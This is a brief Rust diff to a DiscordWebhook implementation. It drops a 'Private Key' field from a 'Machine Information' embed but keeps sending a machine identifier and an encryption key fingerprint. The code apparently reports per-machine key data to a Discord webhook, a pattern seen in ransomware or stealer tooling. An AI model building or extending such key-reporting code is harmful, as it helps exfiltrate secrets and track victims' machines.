@@ -99,7 +99,6 @@ impl DiscordWebhook {
                 "title": "Machine Information",
                 "color": 0x3D2022,
                 "fields": [
-                    { "name": "Private Key", "value": &p.private_key, "inline": false },
                     { "name": "Machine Identifier", "value": &p.machine_identifier, "inline": false },
                     { "name": "Encryption Key Fingerprint", "value": &p.encryption_key_fingerprint, "inline": false }
                 ]
